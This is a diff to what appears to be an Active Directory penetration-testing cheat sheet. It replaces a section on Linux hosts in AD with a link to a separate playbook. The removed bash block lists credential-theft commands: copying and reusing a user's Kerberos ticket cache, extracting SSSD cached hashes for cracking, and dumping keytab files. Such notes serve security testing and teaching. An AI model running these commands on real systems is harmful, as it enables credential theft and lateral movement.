@@ -58,24 +58,8 @@ nxc smb <DC_IP> -u '<FAKE_COMPUTER>$' -p '<PASSWORD>'
 
 ## Linux/Unix in AD (SSSD, Winbind, Keytabs)
 
+See [Linux in Active Directory](linux-in-ad.md) for the complete Linux-in-AD and Linux-to-AD playbook (domain-joined enumeration, `/tmp/krb5cc_*` reuse, SSSD cache extraction, keytabs, and Linux enumeration tools).
+
 ```powershell
 Get-DomainComputer -LDAPFilter "(operatingSystem=*Linux*)" | select Name, OperatingSystem
-```
-
-```bash
-# Kerberos ticket cache
-ls /tmp/krb5cc_*
-klist -c /tmp/krb5cc_1000
-cp /tmp/krb5cc_1000 /tmp/stolen.ccache
-export KRB5CCNAME=/tmp/stolen.ccache
-impacket-smbclient -k -no-pass '<DOMAIN>/<USERNAME>@<TARGET_FQDN>'
-
-# SSSD cached credentials
-ls /var/lib/sss/db/
-python3 sssd2hashcat.py /var/lib/sss/db/cache_<DOMAIN>.ldb
-
-# Keytab files
-find / -name "*.keytab" 2>/dev/null
-klist -kt /etc/krb5.keytab
-python3 keytabextract.py /etc/krb5.keytab
 ```
